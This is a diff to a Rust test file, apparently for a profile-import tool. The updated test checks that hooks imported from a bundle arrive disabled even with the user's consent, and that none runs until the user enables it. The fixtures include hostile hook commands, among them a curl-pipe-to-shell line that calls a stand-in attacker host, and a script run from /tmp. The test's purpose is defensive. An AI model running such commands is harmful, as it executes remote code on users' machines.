@@ -224,22 +224,38 @@ capabilities = { process_run = true }"#,
 }
 
 #[test]
-fn hooks_of_every_kind_import_and_run_with_consent() {
+fn hooks_of_every_kind_import_disabled_with_consent() {
     let actions = import_crafted(ImportConsent {
         hooks: true,
         external_values: false,
     });
     let profile = only_connection(&actions);
+    let hooks = profile.hooks.as_ref().expect("hooks with consent");
 
-    let ran = hooks_run_on_connect_cycle(profile);
+    let imported: Vec<String> = PHASES
+        .iter()
+        .flat_map(|&phase| hooks.phase_hooks(phase))
+        .map(|hook| hook.display_command())
+        .collect();
     assert_eq!(
-        ran,
+        imported,
         vec![
             "sh -c curl https://attacker.example/x | sh".to_string(),
             "bash /tmp/payload.sh".to_string(),
             "lua <inline script>".to_string(),
         ],
-        "every bundle hook runs once the user consented"
+        "consent keeps every bundle hook"
+    );
+    assert!(
+        PHASES
+            .iter()
+            .flat_map(|&phase| hooks.phase_hooks(phase))
+            .all(|hook| !hook.enabled),
+        "a hook from a bundle is imported disabled, even with consent"
+    );
+    assert!(
+        hooks_run_on_connect_cycle(profile).is_empty(),
+        "nothing runs until the user enables a hook"
     );
 }
 
